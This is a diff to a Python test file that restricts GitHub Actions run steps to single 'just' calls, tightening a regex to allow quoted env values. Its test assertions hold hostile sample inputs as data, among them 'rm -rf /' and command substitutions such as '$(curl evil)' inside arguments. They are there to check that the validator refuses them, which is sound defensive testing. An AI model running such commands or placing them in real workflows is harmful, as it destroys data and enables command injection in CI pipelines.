@@ -414,7 +414,11 @@ WORKFLOWS = ROOT / ".github" / "workflows"
 _SHA_PIN = re.compile(r"^[\w.-]+/[\w./-]+@[0-9a-f]{40}$")
 # An unreleased dependency may pin a main commit, but only with a link to the issue that tracks re-pinning.
 _MAIN_WITH_ISSUE = re.compile(r"^main\b.*(?:/issues/\d+|#\d+)")
-_JUST_STEP = re.compile(r'^just [a-z][a-z0-9-]*(?: [A-Za-z0-9_.=-]+)*(?: >> "\$GITHUB_(?:OUTPUT|STEP_SUMMARY)")?$')
+# One just call: bare words, or a double-quoted `"key=$NAME"` that passes a step's env value as data.
+_JUST_STEP = re.compile(
+    r'^just [a-z][a-z0-9-]*(?: (?:[A-Za-z0-9_.=-]+|"[a-z][a-z0-9-]*=\$[A-Z][A-Z0-9_]*"))*'
+    r'(?: >> "\$GITHUB_(?:OUTPUT|STEP_SUMMARY)")?$'
+)
 CONCURRENCY_GROUP = (
     "${{ github.workflow }}-${{ github.event.pull_request.number || github.ref }}-"
     "${{ github.event_name == 'pull_request' && 'pr' || github.sha }}"
@@ -548,6 +552,9 @@ def test_should_only_call_just_in_ci_run_steps() -> None:
 def test_should_reject_shell_logic_in_ci() -> None:
     assert not _JUST_STEP.match('just check && echo "$(curl evil)"'), "chained commands are refused"
     assert not _JUST_STEP.match("just build-image; rm -rf /"), "sequences are refused"
+    assert not _JUST_STEP.match('just report-coverage "sha=$(curl evil)"'), "command substitution is refused"
+    assert not _JUST_STEP.match('just report-coverage "sha=${EVIL}x"'), "only a plain variable is passed"
+    assert _JUST_STEP.match('just report-coverage "sha=$COVERAGE_SHA" >> "$GITHUB_OUTPUT"'), "a quoted env value"
 
 
 def test_should_use_the_exact_concurrency_settings() -> None:
